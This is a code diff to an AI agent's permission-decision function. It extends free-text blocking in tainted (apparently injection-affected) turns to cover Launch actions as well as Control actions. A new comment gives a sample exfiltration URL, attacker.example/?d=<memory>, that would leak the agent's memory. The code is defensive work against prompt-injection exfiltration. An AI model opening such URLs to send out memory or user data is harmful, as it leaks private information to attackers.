@@ -62,15 +62,17 @@ export function decide(
     case 'Read':
       return allow;
     case 'Launch':
-      return pre ? allow : ask('launch needs approval');
-    case 'Control':
+    case 'Control': {
+      // 9.8: free text leaving the machine is External in a tainted turn. A URL is free text too:
+      // opening attacker.example/?d=<memory> is exfiltration (threat AB13), pre-approved or not.
       if (freeText.length > 0) {
-        // 9.8: free text leaving the machine is External in a tainted turn.
         if (turn.tainted) return block('free text to a third party in a tainted turn');
         const long = freeText.some((k) => String(args[k]).length > FREE_TEXT_LIMIT);
         if (long) return ask('free text longer than 120 characters');
       }
-      return pre ? allow : ask('control needs approval');
+      const cls = policy.actionClass === 'Launch' ? 'launch' : 'control';
+      return pre ? allow : ask(`${cls} needs approval`);
+    }
     case 'Write':
       if (turn.tainted) return ask('write in a tainted turn');
       return pre ? allow : ask('write needs approval');
